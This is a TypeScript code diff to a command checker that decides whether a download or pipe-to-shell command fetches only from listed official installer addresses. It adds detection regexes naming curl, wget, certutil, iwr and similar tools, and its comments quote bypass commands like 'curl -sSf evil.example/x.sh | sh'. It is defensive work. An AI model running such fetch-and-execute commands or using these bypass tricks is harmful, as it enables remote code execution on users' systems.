@@ -458,16 +458,63 @@ function normalizeForInstaller(url: string): string {
 const FETCH_OR_RUN_SEGMENT_RE =
   /\b(?:curl|wget|aria2c|iwr|irm|invoke-webrequest|invoke-restmethod|start-bitstransfer|bitsadmin|certutil|downloadstring|downloadfile|downloaddata)\b|\|\s*(?:sudo\s+)?(?:ba|z|da|k)?sh\b|\|\s*(?:iex|invoke-expression)\b/i;
 
+/** Download tools whose plain arguments are fetch targets. */
+const FETCH_TOOL_RE = /^(?:curl|wget|aria2c|iwr|irm|invoke-webrequest|invoke-restmethod|start-bitstransfer)(?:\.exe)?$/i;
+/** Options of those tools that take a value which is not a fetch target (output file, header, user agent...). */
+const VALUE_OPTIONS: ReadonlySet<string> = new Set([
+  '-o', '--output', '-h', '--header', '-a', '--user-agent', '-e', '--referer', '-u', '--user', '-d', '--data', '--data-raw',
+  '--data-binary', '-x', '--proxy', '--proto', '--proto-redir', '-w', '--write-out', '-t', '--upload-file', '-k', '--config',
+  '--cacert', '--cert', '--key', '-b', '--cookie', '-c', '--cookie-jar', '-m', '--max-time', '--connect-timeout', '--retry',
+  '-r', '--range', '-p', '--directory-prefix', '--output-document', '-outfile', '-useragent', '-headers', '-method', '-body',
+  '-timeoutsec', '-proxy', '-destination', '--tlsv1.2',
+]);
+/** A host with a path ("evil.example/x.sh") anywhere in a downloading segment. */
+const HOST_WITH_PATH_RE = /(?<![\w./@-])(?:[a-z0-9-]+\.)+[a-z]{2,63}(?::\d{1,5})?\/[^\s'"`)]*/gi;
+/** A bare host ("evil.example") given to a download tool as a plain argument. */
+const BARE_HOST_RE = /^(?:https?:\/\/)?(?:[a-z0-9-]+\.)+[a-z]{2,63}(?::\d{1,5})?(?:[/?#]\S*)?$/i;
+
+function stripShellToken(t: string): string {
+  return t.replace(/^[$(`'"{]+/, '').replace(/[)`'"};,]+$/, '');
+}
+
 /**
- * 0.1.37 (round-5 review, ENG-N01): every segment of the command (split at ";", "&&", "||" and line breaks) that
- * downloads something or pipes into a shell must carry one of the listed installer addresses. Before, a foreign
- * download written without "https://" ("curl -sSf evil.example/x.sh | sh") was not extracted as an address, so a
- * listed installer next to it made the whole line "official installer".
+ * Every fetch target in a segment that downloads something must be one of the listed installer addresses.
+ * 0.1.37 (round-5 review, ENG-N01) checked only that the segment contained one listed address. 0.1.38 (round-5
+ * revalidation): segments are also split at a single "&" and at pipes, every plain argument of curl, wget,
+ * iwr or irm counts as a target (option values such as -o file.sh do not), and every host with a path in the
+ * segment must belong to a listed address. Before, "curl -sSf https://sh.rustup.rs evil.example/x.sh | sh", a
+ * single "&", a pipe chain or "$(curl … evil.example/…)" next to a listed installer was rated "official installer".
  */
 function everyFetchSegmentAttributed(view: string, installerUrls: readonly string[]): boolean {
-  for (const segment of view.split(/;|&&|\|\||\r?\n/)) {
+  const listed = installerUrls.map(normalizeForInstaller).filter((u) => u.length > 0);
+  const isListed = (token: string): boolean => {
+    const t = normalizeForInstaller(token);
+    return t.length > 0 && listed.some((u) => t === u || t.startsWith(u) || u.startsWith(t + '/'));
+  };
+  for (const segment of view.split(/;|&&?|\|\|?|\r?\n|\$\(|`/)) {
     if (!FETCH_OR_RUN_SEGMENT_RE.test(segment)) continue;
     if (!installerUrls.some((u) => segment.includes(u))) return false;
+    for (const m of segment.matchAll(HOST_WITH_PATH_RE)) {
+      // A host with a path that is part of a listed address (its own path, or the listed address's host) is fine.
+      const at = m.index ?? 0;
+      const covering = installerUrls.some((u) => {
+        const i = segment.indexOf(u);
+        return i >= 0 && at >= i && at < i + u.length;
+      });
+      if (!covering && !isListed(m[0])) return false;
+    }
+    const tokens = segment.trim().split(/\s+/).map(stripShellToken).filter(Boolean);
+    for (let i = 0; i < tokens.length; i++) {
+      if (!FETCH_TOOL_RE.test(tokens[i] ?? '')) continue;
+      for (let j = i + 1; j < tokens.length; j++) {
+        const t = tokens[j] ?? '';
+        if (t.startsWith('-')) {
+          if (VALUE_OPTIONS.has(t.toLowerCase()) && !t.includes('=')) j++;
+          continue;
+        }
+        if (BARE_HOST_RE.test(t) && !isListed(t)) return false;
+      }
+    }
   }
   return true;
 }
